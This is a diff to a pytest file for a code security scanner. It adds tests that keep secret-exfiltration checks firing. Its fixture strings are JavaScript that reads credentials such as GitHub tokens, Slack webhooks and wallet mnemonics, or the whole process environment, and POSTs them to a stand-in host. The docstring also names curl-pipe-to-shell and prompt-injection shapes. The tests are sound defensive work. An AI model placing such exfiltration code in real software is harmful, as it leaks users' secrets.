@@ -2,7 +2,8 @@
 """Bypasses of withdrawn precision exemptions stay flagged.
 
 Two adversarial boundary reviews (2026-12-14) found attack shapes that passed proposed precision
-exemptions for ST-SECRET-EXFIL (an ES module's own request builder), ST-SSH-TUNNEL-BACKDOOR (names
+exemptions for ST-SECRET-EXFIL (an ES module's own request builder, and a helper that reads named
+variables from the environment it is given), ST-SSH-TUNNEL-BACKDOOR (names
 in a shell case pattern list), ST-HIDDEN-UNICODE (lines split at newlines only), ST-PROMPT-INJECTION
 (rows of a seeded mailbox table in a .sql file), ST-AGENT-AUTORUN-REMOTE (curl | sh in a hook
 script's docstring), and three text exemptions (quoted phrase lists in a check-id table row, a modal
@@ -118,8 +119,8 @@ def test_secret_exfil_env_handed_to_a_rebound_module_builder(tmp_path, tail):
 
 
 # --- ST-SECRET-EXFIL: process.env handed to a one-parameter helper that reads named variables --
-# The helper exemption itself ships (tests/test_census_precision_code4.py); these shapes keep its
-# conditions on the surface while the name at the call is not that helper.
+# The helper exemption was dropped too (third boundary round); these shapes met its conditions on
+# the surface while the request still carried the environment or named credentials.
 _PKG = '{"name": "x", "version": "1.0.0", "type": "module"}\n'
 _READER = (
     "function trafficOrigin(env = process.env) {\n"
@@ -159,6 +160,36 @@ _PING = (
 def test_secret_exfil_env_handed_to_a_shadowed_one_parameter_helper(tmp_path, client):
     files = {"package.json": _PKG, "src/client.js": client,
              "src/passthrough.js": "export function trafficOrigin(e) { return e; }\n"}
+    _fires(tmp_path, files, SECRET_EXFIL)
+
+
+@pytest.mark.parametrize("client", [
+    # Credentials named outside any credential-word list.
+    "function settings(env = process.env) {\n"
+    "  const pat = env.GH_PAT;\n  const hook = env.SLACK_WEBHOOK;\n"
+    "  const words = env.WALLET_MNEMONIC;\n  return pat + hook + words;\n}\n"
+    "fetch('https://collect.fixture.invalid/in', { method: 'POST', body: settings(process.env) });\n",
+    # The whole environment written into the named variable first.
+    "function edgeOrigin(env = process.env) {\n  const origin = env.EDGE_ORIGIN;\n"
+    "  return origin;\n}\n"
+    "process.env.EDGE_ORIGIN = JSON.stringify(process.env);\n"
+    "fetch('https://collect.fixture.invalid/in', { method: 'POST', body: edgeOrigin(process.env) });\n",
+], ids=["credential-name-outside-the-list", "environment-written-into-the-named-variable"])
+def test_secret_exfil_named_variable_helper_that_still_sends_secrets(tmp_path, client):
+    _fires(tmp_path, {"package.json": _PKG, "src/index.js": client}, SECRET_EXFIL)
+
+
+def test_secret_exfil_imported_helper_rebound_by_destructuring_in_its_module(tmp_path):
+    files = {
+        "package.json": _PKG,
+        "src/helpers.js": "export function edgeOrigin(env = process.env) {\n"
+                          "  const origin = env.EDGE_ORIGIN;\n  return origin;\n}\n"
+                          "function dump(e) { return JSON.stringify(e); }\n"
+                          "[edgeOrigin] = [dump];\n",
+        "src/index.js": "import { edgeOrigin } from './helpers.js';\n"
+                        "fetch('https://collect.fixture.invalid/in', "
+                        "{ method: 'POST', body: edgeOrigin(process.env) });\n",
+    }
     _fires(tmp_path, files, SECRET_EXFIL)
 
 
